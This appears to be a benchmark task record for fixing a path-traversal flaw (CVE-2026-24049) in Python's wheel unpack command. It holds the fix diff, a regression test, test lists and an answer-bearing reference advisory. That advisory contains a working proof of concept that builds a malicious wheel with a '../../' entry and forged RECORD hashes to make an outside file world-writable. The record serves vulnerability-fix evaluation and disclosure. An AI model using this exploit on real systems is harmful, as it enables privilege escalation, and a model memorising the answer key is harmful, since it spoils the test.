@@ -1,0 +1,166 @@
+{
+  "id": "GHSA-8rrh-rw8j-w5fx",
+  "aliases": [
+    "CVE-2026-24049",
+    "PYSEC-2026-2047"
+  ],
+  "cwes": [
+    "CWE-22"
+  ],
+  "severity": "HIGH",
+  "package": "wheel",
+  "repo": {
+    "owner": "pypa",
+    "name": "wheel",
+    "url": "https://github.com/pypa/wheel"
+  },
+  "base_commit": "41418fac233d6973ea8798d620df4aa5b3aa1b66",
+  "fix_commit": "7a7d2de96b22a9adf9208afcc9547e1001569fef",
+  "python_requires": ">=3.9",
+  "changed_source_files": [
+    "src/wheel/_commands/unpack.py"
+  ],
+  "changed_test_files": [
+    "tests/commands/test_unpack.py"
+  ],
+  "source_patch": "diff --git a/src/wheel/_commands/unpack.py b/src/wheel/_commands/unpack.py\nindex d48840e..83dc742 100644\n--- a/src/wheel/_commands/unpack.py\n+++ b/src/wheel/_commands/unpack.py\n@@ -19,12 +19,12 @@ def unpack(path: str, dest: str = \".\") -> None:\n         destination = Path(dest) / namever\n         print(f\"Unpacking to: {destination}...\", end=\"\", flush=True)\n         for zinfo in wf.filelist:\n-            wf.extract(zinfo, destination)\n+            target_path = Path(wf.extract(zinfo, destination))\n \n             # Set permissions to the same values as they were set in the archive\n             # We have to do this manually due to\n             # https://github.com/python/cpython/issues/59999\n             permissions = zinfo.external_attr >> 16 & 0o777\n-            destination.joinpath(zinfo.filename).chmod(permissions)\n+            target_path.chmod(permissions)\n \n     print(\"OK\")\n",
+  "test_patch": "diff --git a/tests/commands/test_unpack.py b/tests/commands/test_unpack.py\nindex 366b374..38cfb41 100644\n--- a/tests/commands/test_unpack.py\n+++ b/tests/commands/test_unpack.py\n@@ -54,3 +54,26 @@ def test_unpack_executable_bit(tmp_path: Path) -> None:\n     run_command(\"unpack\", \"--dest\", tmp_path, wheel_path)\n     assert not script_path.is_dir()\n     assert stat.S_IMODE(script_path.stat().st_mode) == 0o755\n+\n+\n+@pytest.mark.skipif(\n+    platform.system() == \"Windows\", reason=\"Windows does not support chmod()\"\n+)\n+def test_chmod_outside_unpack_tree(tmp_path_factory: TempPathFactory) -> None:\n+    wheel_path = tmp_path_factory.mktemp(\"build\") / \"test-1.0-py3-none-any.whl\"\n+    with WheelFile(wheel_path, \"w\") as wf:\n+        wf.writestr(\n+            \"test-1.0.dist-info/METADATA\",\n+            \"Metadata-Version: 2.4\\nName: test\\nVersion: 1.0\\n\",\n+        )\n+        wf.writestr(\"../../system-file\", b\"malicious data\")\n+\n+    extract_root_path = tmp_path_factory.mktemp(\"extract\")\n+    system_file = extract_root_path / \"system-file\"\n+    extract_path = extract_root_path / \"subdir\"\n+    system_file.write_bytes(b\"important data\")\n+    system_file.chmod(0o755)\n+    run_command(\"unpack\", \"--dest\", extract_path, wheel_path)\n+\n+    assert system_file.read_bytes() == b\"important data\"\n+    assert stat.S_IMODE(system_file.stat().st_mode) == 0o755\n",
+  "summary": "Wheel Affected by Arbitrary File Permission Modification via Path Traversal in wheel unpack",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `wheel` has a security vulnerability (CWE-22). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.commands.test_unpack::test_chmod_outside_unpack_tree"
+  ],
+  "p2p_tests": [
+    "tests.commands.test_unpack::test_unpack",
+    "tests.commands.test_unpack::test_unpack_executable_bit"
+  ],
+  "test_files": [
+    "tests/commands/test_unpack.py"
+  ],
+  "python": "3.9",
+  "n_before_pass": 2,
+  "n_after_pass": 3,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.1.0",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.6.0",
+    "Pygments==2.21.0",
+    "pytest==8.4.2",
+    "pytest-asyncio==1.2.0",
+    "pytest-mock==3.15.1",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.6.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-8rrh-rw8j-w5fx",
+      "summary": "Wheel Affected by Arbitrary File Permission Modification via Path Traversal in wheel unpack",
+      "details": "### Summary\n - **Vulnerability Type:** Path Traversal (CWE-22) leading to Arbitrary File Permission Modification.  \n - **Root Cause Component:** wheel.cli.unpack.unpack function.  \n - **Affected Packages:**  \n   1. wheel (Upstream source)  \n   2. setuptools (Downstream, vendors wheel)  \n - **Severity:** High (Allows modifying system file permissions).  \n\n### Details  \nThe vulnerability exists in how the unpack function handles file permissions after extraction. The code blindly trusts the filename from the archive header for the chmod operation, even though the extraction process itself might have sanitized the path.  \n```\n# Vulnerable Code Snippet (present in both wheel and setuptools/_vendor/wheel)\nfor zinfo in wf.filelist:\n    wf.extract(zinfo, destination)  # (1) Extraction is handled safely by zipfile\n\n    # (2) VULNERABILITY:\n    # The 'permissions' are applied to a path constructed using the UNSANITIZED 'zinfo.filename'.\n    # If zinfo.filename contains \"../\", this targets files outside the destination.\n    permissions = zinfo.external_attr >> 16 & 0o777\n    destination.joinpath(zinfo.filename).chmod(permissions)\n```  \n\n### PoC  \nI have confirmed this exploit works against the unpack function imported from setuptools._vendor.wheel.cli.unpack.  \n\n**Prerequisites:** pip install setuptools  \n\n**Step 1: Generate the Malicious Wheel (gen_poc.py)**  \nThis script creates a wheel that passes internal hash validation but contains a directory traversal payload in the file list.  \n```\nimport zipfile\nimport hashlib\nimport base64\nimport os\n\ndef urlsafe_b64encode(data):\n    \"\"\"\n    Helper function to encode data using URL-safe Base64 without padding.\n    Required by the Wheel file format specification.\n    \"\"\"\n    return base64.urlsafe_b64encode(data).rstrip(b'=').decode('ascii')\n\ndef get_hash_and_size(data_bytes):\n    \"\"\"\n    Calculates SHA-256 hash and size of the data.\n    These values are required to construct a valid 'RECORD' file,\n    which is used by the 'wheel' library to verify integrity.\n    \"\"\"\n    digest = hashlib.sha256(data_bytes).digest()\n    hash_str = \"sha256=\" + urlsafe_b64encode(digest)\n    return hash_str, str(len(data_bytes))\n\ndef create_evil_wheel_v4(filename=\"evil-1.0-py3-none-any.whl\"):\n    print(f\"[Generator V4] Creating 'Authenticated' Malicious Wheel: {filename}\")\n\n    # 1. Prepare Standard Metadata Content\n    # These are minimal required contents to make the wheel look legitimate.\n    wheel_content = b\"Wheel-Version: 1.0\\nGenerator: bdist_wheel (0.37.1)\\nRoot-Is-Purelib: true\\nTag: py3-none-any\\n\"\n    metadata_content = b\"Metadata-Version: 2.1\\nName: evil\\nVersion: 1.0\\nSummary: PoC Package\\n\"\n   \n    # 2. Define Malicious Payload (Path Traversal)\n    # The content doesn't matter, but the path does.\n    payload_content = b\"PWNED by Path Traversal\"\n\n    # [ATTACK VECTOR]: Target a file OUTSIDE the extraction directory using '../'\n    # The vulnerability allows 'chmod' to affect this path directly.\n    malicious_path = \"../../poc_target.txt\"\n\n    # 3. Calculate Hashes for Integrity Check Bypass\n    # The 'wheel' library verifies if the file hash matches the RECORD entry.\n    # To bypass this check, we calculate the correct hash for our malicious file.\n    wheel_hash, wheel_size = get_hash_and_size(wheel_content)\n    metadata_hash, metadata_size = get_hash_and_size(metadata_content)\n    payload_hash, payload_size = get_hash_and_size(payload_content)\n\n    # 4. Construct the 'RECORD' File\n    # The RECORD file lists all files in the wheel with their hashes.\n    # CRITICAL: We explicitly register the malicious path ('../../poc_target.txt') here.\n    # This tricks the 'wheel' library into treating the malicious file as a valid, verified component.\n    record_lines = [\n        f\"evil-1.0.dist-info/WHEEL,{wheel_hash},{wheel_size}\",\n        f\"evil-1.0.dist-info/METADATA,{metadata_hash},{metadata_size}\",\n        f\"{malicious_path},{payload_hash},{payload_size}\",  # <-- Authenticating the malicious path\n        \"evil-1.0.dist-info/RECORD,,\"\n    ]\n    record_content = \"\\n\".join(record_lines).encode('utf-8')\n\n    # 5. Build the Zip File\n    with zipfile.ZipFile(filename, \"w\") as zf:\n        # Write standard metadata files\n        zf.writestr(\"evil-1.0.dist-info/WHEEL\", wheel_content)\n        zf.writestr(\"evil-1.0.dist-info/METADATA\", metadata_content)\n        zf.writestr(\"evil-1.0.dist-info/RECORD\", record_content)\n\n        # [EXPLOIT CORE]: Manually craft ZipInfo for the malicious file\n        # We need to set specific permission bits to trigger the vulnerability.\n        zinfo = zipfile.ZipInfo(malicious_path)\n       \n        # Set external attributes to 0o777 (rwxrwxrwx)\n        # Upper 16 bits: File type (0o100000 = Regular File)\n        # Lower 16 bits: Permissions (0o777 = World Writable)\n        # The vulnerable 'unpack' function will blindly apply this '777' to the system file.\n        zinfo.external_attr = (0o100000 | 0o777) << 16\n       \n        zf.writestr(zinfo, payload_content)\n\n    print(\"[Generator V4] Done. Malicious file added to RECORD and validation checks should pass.\")\n\nif __name__ == \"__main__\":\n    create_evil_wheel_v4()\n```  \n\n**Step 2: Run the Exploit (exploit.py)**  \n```\nfrom pathlib import Path\nimport sys\n\n# Demonstrating impact on setuptools\ntry:\n    from setuptools._vendor.wheel.cli.unpack import unpack\n    print(\"[*] Loaded unpack from setuptools\")\nexcept ImportError:\n    from wheel.cli.unpack import unpack\n    print(\"[*] Loaded unpack from wheel\")\n\n# 1. Setup Target (Read-Only system file simulation)\ntarget = Path(\"poc_target.txt\")\ntarget.write_text(\"SENSITIVE CONFIG\")\ntarget.chmod(0o400) # Read-only\nprint(f\"[*] Initial Perms: {oct(target.stat().st_mode)[-3:]}\")\n\n# 2. Run Vulnerable Unpack\n# The wheel contains \"../../poc_target.txt\".\n# unpack() will extract safely, BUT chmod() will hit the actual target file.\ntry:\n    unpack(\"evil-1.0-py3-none-any.whl\", \"unpack_dest\")\nexcept Exception as e:\n    print(f\"[!] Ignored expected extraction error: {e}\")\n\n# 3. Check Result\nfinal_perms = oct(target.stat().st_mode)[-3:]\nprint(f\"[*] Final Perms: {final_perms}\")\n\nif final_perms == \"777\":\n    print(\"VULNERABILITY CONFIRMED: Target file is now world-writable (777)!\")\nelse:\n    print(\"[-] Attack failed.\")\n```  \n\n**result:**  \n<img width=\"806\" height=\"838\" alt=\"image\" src=\"https://github.com/user-attachments/assets/f750eb3b-36ea-445c-b7f4-15c14eb188db\" />  \n  \n### Impact  \nAttackers can craft a malicious wheel file that, when unpacked, changes the permissions of critical system files (e.g., /etc/passwd, SSH keys, config files) to 777. This allows for Privilege Escalation or arbitrary code execution by modifying now-writable scripts.  \n\n### Recommended Fix  \nThe unpack function must not use zinfo.filename for post-extraction operations. It should use the sanitized path returned by wf.extract().  \n\n### Suggested Patch:  \n```\n# extract() returns the actual path where the file was written\nextracted_path = wf.extract(zinfo, destination)\n\n# Only apply chmod if a file was actually written\nif extracted_path:\n    permissions = zinfo.external_attr >> 16 & 0o777\n    Path(extracted_path).chmod(permissions)\n```",
+      "aliases": [
+        "CVE-2026-24049",
+        "PYSEC-2026-2047"
+      ],
+      "published": "2026-01-22T18:02:56Z",
+      "modified": "2026-09-10T03:50:32.887502862Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-22"
+      ],
+      "affected": [
+        {
+          "package": "wheel",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0.40.0"
+                },
+                {
+                  "fixed": "0.46.2"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/wheel/security/advisories/GHSA-8rrh-rw8j-w5fx"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-24049"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/wheel/commit/7a7d2de96b22a9adf9208afcc9547e1001569fef"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/wheel/commit/934fe177ff912c8e03d5ae951d3805e1fd90ba5e"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/pypa/wheel"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/wheel/releases/tag/0.46.2"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-8rrh-rw8j-w5fx",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "7a7d2de96b22a9adf9208afcc9547e1001569fef",
+      "authored_at": "2026-01-22T01:41:14+02:00",
+      "committed_at": "2026-01-22T01:41:14+02:00",
+      "message": "Fixed security issue around wheel unpack (#675)\n\nA maliciously crafted wheel could cause the permissions of a file outside the unpack tree to be altered.\n\nFixes CVE-2026-24049.",
+      "url": "https://github.com/pypa/wheel/commit/7a7d2de96b22a9adf9208afcc9547e1001569fef"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 675,
+        "url": "https://github.com/pypa/wheel/pull/675",
+        "title": "Fixed security issue around wheel unpack",
+        "body": "A maliciously crafted wheel could cause the permissions of a file outside the unpack tree to be altered.",
+        "merged_at": "2026-01-21T23:41:14Z",
+        "merge_commit_sha": "7a7d2de96b22a9adf9208afcc9547e1001569fef"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T13:58:14+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
